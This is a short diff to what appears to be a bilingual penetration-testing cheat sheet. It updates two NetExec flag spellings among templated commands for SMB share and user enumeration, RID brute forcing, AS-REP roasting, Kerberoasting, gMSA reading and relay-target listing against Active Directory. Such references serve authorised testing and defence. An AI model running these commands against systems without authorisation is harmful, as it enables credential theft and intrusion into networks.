@@ -43,7 +43,7 @@ snmpwalk -v 3 -l authPriv -u <USER> -a SHA -A '<PASS>' -x AES -X '<PASS>' <RHOST
   (("Listing", "Listar"), "bash", """nxc smb <SUBNET> --gen-relay-list targets.txt
 nxc smb <RHOST> -u '' -p '' --shares
 nxc smb <RHOST> -u guest -p '' --shares
-nxc smb <RHOST> -u <USER> -p '<PASS>' --shares --filter-shares READ WRITE
+nxc smb <RHOST> -u <USER> -p '<PASS>' --shares read,write
 nxc smb <RHOST> -u <USER> -p '<PASS>' --users
 nxc smb <RHOST> -u <USER> -p '<PASS>' --rid-brute 10000
 nxc smb <RHOST> -u <USER> -p '<PASS>' --sessions
@@ -67,7 +67,7 @@ ldapsearch -x -H ldap://<DC_IP> -D '<USER>@<DOMAIN>' -w '<PASS>' -b '<DOMAIN_DN>
 nxc ldap <DC_IP> -u <USER> -p '<PASS>' --users
 nxc ldap <DC_IP> -u <USER> -p '<PASS>' --asreproast asrep.txt
 nxc ldap <DC_IP> -u <USER> -p '<PASS>' --kerberoasting tickets.txt
-nxc ldap <DC_IP> -u <USER> -p '<PASS>' --trusted-for-delegation
+nxc ldap <DC_IP> -u <USER> -p '<PASS>' --find-delegation
 nxc ldap <DC_IP> -u <USER> -p '<PASS>' -M maq
 nxc ldap <DC_IP> -u <USER> -p '<PASS>' -M get-desc-users
 nxc ldap <DC_IP> -u <USER> -p '<PASS>' --gmsa
